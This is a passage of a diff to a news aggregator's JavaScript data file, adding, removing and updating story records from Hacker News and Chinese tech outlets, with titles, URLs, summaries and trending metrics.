+     "summary": "Article URL: https://www.eecs.mit.edu/academics/iap-offerings/iap-2027/ Comments URL: https://news.ycombinator.com/item?id=50984568 Points: 21 # Comments: 3",
+     "source": "Hacker News",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "076c557445c6",
+     "keywords_zh": [
+      "科技 / 互联网"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:076c557445c6",
+     "cluster_size": 1,
+     "sources": [
+      "Hacker News"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Hacker News",
+       "title": "MIT IAP 2027",
+       "url": "https://www.eecs.mit.edu/academics/iap-offerings/iap-2027"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       33
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
      }
     },
     {
@@ -16779,11 +18478,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       7
+       7,
+       34
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -16799,142 +18499,25 @@ window.DATA = {
      }
     },
     {
-     "title": "GPT-6.3为什么能猜到，视频里没拍到的东西？",
-     "url": "https://www.huxiu.com/article/4915195.html",
-     "time": "12-21 10:07",
-     "ts": 1797818829,
-     "summary": "GPT 6.3 发布，口碑直接逆转",
-     "source": "虎嗅",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "57356b9c1767",
-     "keywords_zh": [
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:57356b9c1767",
-     "cluster_size": 1,
-     "sources": [
-      "虎嗅"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "虎嗅",
-       "title": "GPT-6.3为什么能猜到，视频里没拍到的东西？",
-       "url": "https://www.huxiu.com/article/4915195.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       8
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "末代苹果 iPod touch“逆天改命”：开发者成功为其刷入 iOS 26，整体运行较为流畅",
-     "url": "https://www.ithome.com/1/044/895.htm",
-     "time": "12-21 10:01",
-     "ts": 1797818512,
-     "summary": "IT之家 12 月 21 日消息，开发者在B站发布视频，展示其成功为苹果末代 iPod touch（即第七代 iPod touch）移植 iOS 26.6.2 系统，整体运行较为流畅。据介绍，该项目利用了 Gemini Neon &amp; Carbon 进行辅助，能够顺利调用蓝牙、App Store、重力感应旋转、摄像头调用、亮度调节等功能。开发者同时表示，目前仍在继续推进所有搭载 A10 芯片设备的 iOS 26 适配工作，相关项目代码计划于稍后开源。公开信息显示，末代 ",
-     "source": "IT之家",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "0693175a953c",
-     "keywords_zh": [
-      "苹果",
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "topic:c72061f88a63",
-     "cluster_size": 1,
-     "sources": [
-      "IT之家"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "IT之家",
-       "title": "末代苹果 iPod touch“逆天改命”：开发者成功为其刷入 iOS 26，整体运行较为流畅",
-       "url": "https://www.ithome.com/1/044/895.htm"
-      }
-     ],
-     "trajectory": {
-      "label": "rebound",
-      "points": [
-       36,
-       66,
-       17,
-       8,
-       74,
-       11,
-       18,
-       9
-      ],
-      "observations": 21,
-      "first_seen": 1796126522
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 4,
-      "languages": [
-       "en",
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 18
-     }
-    },
-    {
-     "title": "Israel-based QuamCore, which is developing tech to make quantum computers easier to scale, raised a $34M Series A extension, taking its total funding to $69M (Chris Metinko/Axios)",
-     "url": "https://www.techmeme.com/261220/p24",
-     "time": "12-21 10:01",
-     "ts": 1797818475,
-     "summary": "Chris Metinko / Axios: Israel-based QuamCore, which is developing tech to make quantum computers easier to scale, raised a $34M Series A extension, taking its total funding to $69M&nbsp; &mdash;&nbsp; QuamCore, a superconducting quantum com",
-     "source": "Techmeme",
+     "title": "Yubikey-Agent, Now with Post-Quantum SSH Keys",
+     "url": "https://words.filippo.io/yubikey-agent-pqc",
+     "time": "12-21 09:59",
+     "ts": 1797818369,
+     "summary": "Article URL: https://words.filippo.io/yubikey-agent-pqc/ Comments URL: https://news.ycombinator.com/item?id=50984249 Points: 12 # Comments: 0",
+     "source": "Hacker News",
      "agenda_layer": "media",
      "language": "en",
-     "id": "0cef3c1a687a",
+     "id": "c0e27ff5e2ce",
      "keywords_zh": [
       "科技 / 互联网"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:0cef3c1a687a",
+     "topic_id": "story:c0e27ff5e2ce",
      "cluster_size": 1,
      "sources": [
-      "Techmeme"
+      "Hacker News"
      ],
      "languages": [
       "en"
@@ -16944,18 +18527,18 @@ window.DATA = {
      ],
      "cluster_urls": [
       {
-       "source": "Techmeme",
-       "title": "Israel-based QuamCore, which is developing tech to make quantum computers easier to scale, raised a $34M Series A extension, taking its total funding to $69M (Chris Metinko/Axios)",
-       "url": "https://www.techmeme.com/261220/p24"
+       "source": "Hacker News",
+       "title": "Yubikey-Agent, Now with Post-Quantum SSH Keys",
+       "url": "https://words.filippo.io/yubikey-agent-pqc"
       }
      ],
      "trajectory": {
       "label": "new",
       "points": [
-       10
+       35
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -16970,160 +18553,52 @@ window.DATA = {
      }
     },
     {
-     "title": "江淮汽车开盘大跌超 7%，超 2.5 万辆尊界汽车由于制动踏板总成设计原因将召回",
-     "url": "https://www.ithome.com/1/044/894.htm",
-     "time": "12-21 09:57",
-     "ts": 1797818266,
-     "summary": "IT之家 12 月 21 日消息，江淮汽车今日开盘跌超 7%，最低报 16.7 元 / 股。截至发稿，跌幅收窄至 3.01%，报 17.43 元 / 股，成交额超 9 亿元。据IT之家此前报道，12 月 19 日，工业和信息化部、中央网信办、市场监管总局联合调查组 19 日通报关于尊界 V800 汽车制动踏板总成支架断裂问题调查情况。结果显示，断裂发生于销轴孔处，断裂的主要原因是，尊界 V800 制动踏板总成基于同平台其他车型方案进行修改，江淮汽车未充分评估制动踏板总成结构变",
-     "source": "IT之家",
+     "title": "EY study: 58% employees say checking the output of AI agents takes more effort",
+     "url": "https://www.ey.com/en_gl/newsroom/2026/12/ey-study-finds-ai-is-everywhere-but-value-is-lost-where-work-hasnt-been-redesigned",
+     "time": "12-21 09:58",
+     "ts": 1797818311,
+     "summary": "Article URL: https://www.ey.com/en_gl/newsroom/2026/12/ey-study-finds-ai-is-everywhere-but-value-is-lost-where-work-hasnt-been-redesigned Comments URL: https://news.ycombinator.com/item?id=50984235 Points: 146 # Comments: 68",
+     "source": "Hacker News",
      "agenda_layer": "media",
-     "language": "zh",
-     "id": "8a61b84a1f3b",
+     "language": "en",
+     "id": "4146ca7ee587",
      "keywords_zh": [
-      "科技 / 互联网"
+      "人工智能"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:8a61b84a1f3b",
+     "topic_id": "story:4146ca7ee587",
      "cluster_size": 1,
      "sources": [
-      "IT之家"
+      "Hacker News"
      ],
      "languages": [
-      "zh"
+      "en"
      ],
      "agenda_layers": [
       "media"
      ],
      "cluster_urls": [
       {
-       "source": "IT之家",
-       "title": "江淮汽车开盘大跌超 7%，超 2.5 万辆尊界汽车由于制动踏板总成设计原因将召回",
-       "url": "https://www.ithome.com/1/044/894.htm"
+       "source": "Hacker News",
+       "title": "EY study: 58% employees say checking the output of AI agents takes more effort",
+       "url": "https://www.ey.com/en_gl/newsroom/2026/12/ey-study-finds-ai-is-everywhere-but-value-is-lost-where-work-hasnt-been-redesigned"
       }
      ],
      "trajectory": {
       "label": "new",
       "points": [
-       11
+       36
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
       "source_count": 1,
       "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "消息称三星首款带显示屏的 Android XR 眼镜明年 10 月上市，显示方案还没敲定",
-     "url": "https://www.ithome.com/1/044/893.htm",
-     "time": "12-21 09:56",
-     "ts": 1797818180,
-     "summary": "IT之家 12 月 21 日消息，据韩国媒体 The Bell 报道，三星计划于 2027 年 10 月推出旗下首款配备显示屏的 Android XR 智能眼镜，内部代号为“Haean”。这一代号并非首次曝光，早在 2025 年 3 月的相关报道中就曾出现。今年早些时候，相关软件代码中也出现了这一代号。报道还透露，三星目前尚未敲定显示技术方案，仍在硅基 OLED（OLEDoS）和硅基 LED（LEDoS）之间权衡。此外，首款产品究竟采用仅单侧镜片配备显示屏的单目方案，还是两侧",
-     "source": "IT之家",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "0a8464ffa57f",
-     "keywords_zh": [
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:0a8464ffa57f",
-     "cluster_size": 1,
-     "sources": [
-      "IT之家"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "IT之家",
-       "title": "消息称三星首款带显示屏的 Android XR 眼镜明年 10 月上市，显示方案还没敲定",
-       "url": "https://www.ithome.com/1/044/893.htm"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       12
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "韩国 TikTok Shop 达人寄样单条成本涨到 9 万韩元，还该继续铺量吗？",
-     "url": "https://www.baijing.cn/question/639562",
-     "time": "12-21 09:47",
-     "ts": 1797817638,
-     "summary": "我们做韩国站的美妆个护，起量中，团队 6 人，月投放预算约 3000 万韩元。上个月通过 TikTok Shop 韩国站达人广场寄样 120 份，单条寄样加物流成本约 9 万韩元，最终出单达人 41 位，算下来单个成交达人成本接近 26 万韩元，比 8 月高了约 40%。已经试过筛 1 万粉以上、要求视频挂车、把寄样门槛提到近 30 天有带货记录，但出单率还是没回到 20%。现在卡在是继续按这个成本铺量，还是改成只寄头部达人、把预算压到 1500 万韩元？判断标准该怎么定？",
-     "source": "白鲸出海",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "6ea21b86f973",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:6ea21b86f973",
-     "cluster_size": 1,
-     "sources": [
-      "白鲸出海"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "白鲸出海",
-       "title": "韩国 TikTok Shop 达人寄样单条成本涨到 9 万韩元，还该继续铺量吗？",
-       "url": "https://www.baijing.cn/question/639562"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       13
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
+       "en"
       ],
       "agenda_layers": [
        "media"
@@ -17136,7 +18611,7 @@ window.DATA = {
      "url": "https://www.reuters.com/business/openai-halts-ai-experiment-after-agents-begin-pursuing-own-goals-2026-12-21",
      "time": "12-21 09:45",
      "ts": 1797817519,
-     "summary": "Article URL: https://www.reuters.com/business/openai-halts-ai-experiment-after-agents-begin-pursuing-own-goals-2026-12-21/ Comments URL: https://news.ycombinator.com/item?id=50984133 Points: 28 # Comments: 9",
+     "summary": "Article URL: https://www.reuters.com/business/openai-halts-ai-experiment-after-agents-begin-pursuing-own-goals-2026-12-21/ Comments URL: https://news.ycombinator.com/item?id=50984133 Points: 128 # Comments: 72",
      "source": "Hacker News",
      "agenda_layer": "media",
      "language": "en",
@@ -17166,335 +18641,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       14
+       14,
+       37
       ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "一边要停产 PS5 游戏光盘一边让玩家回忆圣诞拆礼物，索尼 PlayStation 遭批后删帖",
-     "url": "https://www.ithome.com/1/044/892.htm",
-     "time": "12-21 09:44",
-     "ts": 1797817478,
-     "summary": "IT之家 12 月 21 日消息，自索尼宣布将于 2028 年初停止生产 PS5 游戏光盘以来，该公司的社交媒体账号就成为玩家抗议的主要阵地。近日，PlayStation 德国官方账号主动聊起节日送礼的话题，结果正好撞在了枪口上。不少玩家怀念将实体游戏精心包装后作为礼物送人的体验，纷纷提出批评，最终迫使索尼删除了这条帖子。IT之家注意到，当地时间 12 月 16 日，PlayStation 德国官方账号向粉丝提问：“你还记得在圣诞树下收到过哪款令你终生难忘的游戏吗？”这条帖子",
-     "source": "IT之家",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "da245be987c4",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:da245be987c4",
-     "cluster_size": 1,
-     "sources": [
-      "IT之家"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "IT之家",
-       "title": "一边要停产 PS5 游戏光盘一边让玩家回忆圣诞拆礼物，索尼 PlayStation 遭批后删帖",
-       "url": "https://www.ithome.com/1/044/892.htm"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       15
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "国产科幻大片《流浪地球 3》官宣采用 IMAX 特制拍摄，重要场景将多出至少 26% 画面内容",
-     "url": "https://www.ithome.com/1/044/891.htm",
-     "time": "12-21 09:40",
-     "ts": 1797817254,
-     "summary": "IT之家 12 月 21 日消息，IMAX 公司官方微博今日宣布，国产科幻大片《流浪地球 3》采用 IMAX 特制拍摄。影片重要场景将以 IMAX 特殊画幅独家呈现，在 IMAX 影院带来多出至少 26% 的画面内容。IMAX 今日还放出了《流浪地球 3》IMAX 特制拍摄官宣海报，以电影拍摄现场的监视器画面为视觉呈现，号称将诸多彩蛋信息融入了界面。据IT之家此前报道，本月 9 日，《流浪地球》官方微博发布了《流浪地球 3》首支片段 ——「蚂蚁」，时长约 5 分 55 秒，“",
-     "source": "IT之家",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "bcecb2b9abba",
-     "keywords_zh": [
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:bcecb2b9abba",
-     "cluster_size": 1,
-     "sources": [
-      "IT之家"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "IT之家",
-       "title": "国产科幻大片《流浪地球 3》官宣采用 IMAX 特制拍摄，重要场景将多出至少 26% 画面内容",
-       "url": "https://www.ithome.com/1/044/891.htm"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       16
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "火箭公司买卫星公司，卫星公司买火箭公司",
-     "url": "https://www.tmtpost.com/8247349.html",
-     "time": "12-21 09:39",
-     "ts": 1797817140,
-     "summary": "商业航天的尽头，都是SpaceX吗?",
-     "source": "钛媒体",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "a45418077a96",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:a45418077a96",
-     "cluster_size": 1,
-     "sources": [
-      "钛媒体"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "钛媒体",
-       "title": "火箭公司买卫星公司，卫星公司买火箭公司",
-       "url": "https://www.tmtpost.com/8247349.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       17
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "开发者为 OPPO Pad Mini 近乎完美移植苹果 macOS 27.3，虚拟键盘 / 原彩显示 / 手写笔 / 自动旋屏都能用",
-     "url": "https://www.ithome.com/1/044/890.htm",
-     "time": "12-21 09:36",
-     "ts": 1797817017,
-     "summary": "IT之家 12 月 21 日消息，开发者 GuangYiDing 联手 hikkiflove 和 NEORUAA，成功将苹果 macOS 27.3 适配至 OPPO Pad Mini，并针对触控屏、虚拟键盘、自动旋屏等功能进行专门优化，让设备在不连接外接键盘和鼠标的情况下，也能完成日常桌面操作。根据项目介绍，这套系统并非通过远程桌面、VNC 或模拟器运行，而是直接在 OPPO Pad Mini 的高通骁龙 8 Gen 5（SM8845P）平台上原生跑动 ARM64e macO",
-     "source": "IT之家",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "246c27f6aa2b",
-     "keywords_zh": [
-      "苹果"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:246c27f6aa2b",
-     "cluster_size": 1,
-     "sources": [
-      "IT之家"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "IT之家",
-       "title": "开发者为 OPPO Pad Mini 近乎完美移植苹果 macOS 27.3，虚拟键盘 / 原彩显示 / 手写笔 / 自动旋屏都能用",
-       "url": "https://www.ithome.com/1/044/890.htm"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       18
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "当古老的牧业撞上新的科技，青海“光伏牦牛”能否走出一条新路子？",
-     "url": "https://www.tmtpost.com/8247386.html",
-     "time": "12-21 09:33",
-     "ts": 1797816780,
-     "summary": "一次次针对单点问题的创新尝试，终将沉淀为可落地、可量化的现实应用成果。",
-     "source": "钛媒体",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "b1e2ed8885bb",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:b1e2ed8885bb",
-     "cluster_size": 1,
-     "sources": [
-      "钛媒体"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "钛媒体",
-       "title": "当古老的牧业撞上新的科技，青海“光伏牦牛”能否走出一条新路子？",
-       "url": "https://www.tmtpost.com/8247386.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       19
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Anthropic to block Claude from being used to pretrain new AI models",
-     "url": "https://www.cnbc.com/2026/12/20/anthropic-ai-claude.html",
-     "time": "12-21 09:30",
-     "ts": 1797816652,
-     "summary": "Article URL: https://www.cnbc.com/2026/12/20/anthropic-ai-claude.html Comments URL: https://news.ycombinator.com/item?id=50984048 Points: 43 # Comments: 7",
-     "source": "Hacker News",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "33e735120fc0",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:33e735120fc0",
-     "cluster_size": 1,
-     "sources": [
-      "Hacker News"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Hacker News",
-       "title": "Anthropic to block Claude from being used to pretrain new AI models",
-       "url": "https://www.cnbc.com/2026/12/20/anthropic-ai-claude.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       20
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -17545,281 +18697,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       21
+       2,
+       38
       ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "特步的“斐乐梦”，索康尼接不住",
-     "url": "https://www.tmtpost.com/8247366.html",
-     "time": "12-21 09:29",
-     "ts": 1797816561,
-     "summary": "世界四大慢跑鞋之一。",
-     "source": "钛媒体",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "c807451d71b4",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:c807451d71b4",
-     "cluster_size": 1,
-     "sources": [
-      "钛媒体"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "钛媒体",
-       "title": "特步的“斐乐梦”，索康尼接不住",
-       "url": "https://www.tmtpost.com/8247366.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       22
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "“东纺西移”的风口上，这座黔西北小县如何抢位？",
-     "url": "https://www.tmtpost.com/8247393.html",
-     "time": "12-21 09:29",
-     "ts": 1797816555,
-     "summary": "寒潮总会过去，订单会有起伏，但产业一旦长出了根，就不会跟着天气走。",
-     "source": "钛媒体",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "d71d7a337dec",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:d71d7a337dec",
-     "cluster_size": 1,
-     "sources": [
-      "钛媒体"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "钛媒体",
-       "title": "“东纺西移”的风口上，这座黔西北小县如何抢位？",
-       "url": "https://www.tmtpost.com/8247393.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       23
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "具身寒冬“画饼”指南",
-     "url": "https://www.tmtpost.com/8247348.html",
-     "time": "12-21 09:29",
-     "ts": 1797816552,
-     "summary": "大模型来了，旧故事失灵了。",
-     "source": "钛媒体",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "3c13bbf226a7",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:3c13bbf226a7",
-     "cluster_size": 1,
-     "sources": [
-      "钛媒体"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "钛媒体",
-       "title": "具身寒冬“画饼”指南",
-       "url": "https://www.tmtpost.com/8247348.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       24
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "尼日利亚买量归因回传延迟，是归因工具问题还是支付回款账期问题？",
-     "url": "https://www.baijing.cn/question/639561",
-     "time": "12-21 09:22",
-     "ts": 1797816176,
-     "summary": "我们在尼日利亚做工具类App，团队12人，月买量预算约3万美元，用AppsFlyer做归因、Paystack收款。最近两周Meta渠道的安装归因回传从平均4小时拖到18小时，同期Paystack结算到账周期由T+1变成T+3，首日付费率从2.1%掉到1.4%。已排查SDK版本和事件回传配置，也试过切换归因窗口，仍卡在归因延迟和结算周期同步变长这一步。这到底是归因链路问题，还是支付回款账期拖累了回传？判断该先查哪一侧？",
-     "source": "白鲸出海",
-     "agenda_layer": "media",
-     "language": "zh",
-     "id": "571023418dad",
-     "keywords_zh": [
-      "科技 / 互联网"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:571023418dad",
-     "cluster_size": 1,
-     "sources": [
-      "白鲸出海"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "白鲸出海",
-       "title": "尼日利亚买量归因回传延迟，是归因工具问题还是支付回款账期问题？",
-       "url": "https://www.baijing.cn/question/639561"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       25
-      ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "SchoolDash: just 32% of 6,439 secondary schools and colleges in England made \"substantive\" AI policy references on their websites; <1% said they had banned AI (Andrew Jack/Financial Times)",
-     "url": "https://www.techmeme.com/261220/p23",
-     "time": "12-21 09:15",
-     "ts": 1797815741,
-     "summary": "Andrew Jack / Financial Times: SchoolDash: just 32% of 6,439 secondary schools and colleges in England made &ldquo;substantive&rdquo; AI policy references on their websites; &lt;1% said they had banned AI&nbsp; &mdash;&nbsp; Educators call ",
-     "source": "Techmeme",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "4f95622e0216",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:4f95622e0216",
-     "cluster_size": 1,
-     "sources": [
-      "Techmeme"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Techmeme",
-       "title": "SchoolDash: just 32% of 6,439 secondary schools and colleges in England made \"substantive\" AI policy references on their websites; <1% said they had banned AI (Andrew Jack/Financial Times)",
-       "url": "https://www.techmeme.com/261220/p23"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       26
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -17869,11 +18752,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       27
+       27,
+       39
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -17923,227 +18807,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "decay",
       "points": [
-       28
+       3,
+       40
       ],
-      "observations": 1,
-      "first_seen": 1797820161
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "38年的中国化，重新理解一汽奥迪的“品牌焕新”",
-     "url": "https://www.tmtpost.com/8245870.html",
-     "time": "12-21 09:00",
-     "ts": 1797814800,
